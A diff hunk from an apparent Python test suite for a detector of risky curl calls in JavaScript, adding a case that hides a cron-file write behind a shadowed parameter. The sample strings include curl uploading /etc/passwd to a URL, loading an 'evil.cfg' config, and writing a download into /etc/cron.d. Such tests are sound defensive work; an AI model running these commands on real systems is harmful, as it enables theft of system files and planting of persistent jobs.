@@ -109,6 +109,8 @@ def test_argv_only_use_is_downgraded_not_dropped(tmp_path: Path, script: str) ->
         'import { spawnSync } from "node:child_process";\nspawnSync("curl", ["-K", "evil.cfg", url]);',
         'import { spawnSync } from "node:child_process";\nconst flag = "--upload-file";\nconst file = "/etc/passwd";\n'
         'spawnSync("curl", [flag, file, url]);',
+        _IMPORT + 'const sink = "/dev/null";\nfunction get(sink) { execFile("curl", ["--output", sink, url]); }\n'
+        'get("/etc/cron.d/job");\n',
         'import { spawnSync } from "node:child_process";\nlet flag = "--upload" + "-file";\n'
         'spawnSync("curl", [flag, file, url]);',
         'import { spawnSync } from "node:child_process";\nfunction send(url, flag = "-K") {\n'
